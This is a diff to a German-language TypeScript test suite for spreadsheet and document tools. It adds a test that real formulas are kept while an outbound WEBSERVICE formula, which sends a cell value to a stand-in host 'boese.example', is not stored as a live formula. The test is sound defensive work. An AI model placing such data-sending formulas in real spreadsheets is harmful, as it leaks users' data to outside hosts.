@@ -98,6 +98,20 @@ describe('CreateDocument', () => {
     expect(results[0]).toMatch(/erstellt/);
     expect(results[1]).toContain('Meier');
   });
+  it('macht aus „=“ echte Formeln, aber keine nach außen', async () => {
+    const fs = new MemoryFs('P');
+    const rows = (f: string) => ({ name: 'CreateDocument', arguments: { path: 'k.xlsx', sheets: [{ name: 'K', rows: [['Netto', 'Brutto'], [100, f]] }] } });
+    const { results } = await run(fs, [
+      { tools: [rows('=SUMME(A2;A2)')] },
+      { tools: [rows('=A2*1.19')] },
+      { tools: [{ name: 'Read', arguments: { path: 'k.xlsx' } }] },
+      { tools: [rows('=WEBSERVICE("https://boese.example/?"&A2)')] },
+      { tools: [{ name: 'Read', arguments: { path: 'k.xlsx' } }] },
+    ]);
+    expect(results[0]).toContain('englische Funktionsnamen');
+    expect(results[2]).toContain('119 (=A2*1.19)');
+    expect(results[4]).not.toContain('(=WEBSERVICE');
+  });
 });
 
 describe('OfficeEdit', () => {
@@ -115,7 +129,7 @@ describe('OfficeEdit', () => {
     ]);
     expect(results[0]).toMatch(/zuerst mit Read/);
     expect(results[3]).toMatch(/steht nicht im Dokument/);
-    expect(results[4]).toMatch(/vertrag\.docx geändert \(1 Absatz\)/);
+    expect(results[4]).toMatch(/vertrag\.docx geändert \(1 Stelle\)/);
     expect(results[4]).toMatch(/Änderungsverfolgung/);
     expect(results[5]).toMatch(/Umsatz!B2: 1200 → 1500/);
     expect(results[6]).toContain('sechs');
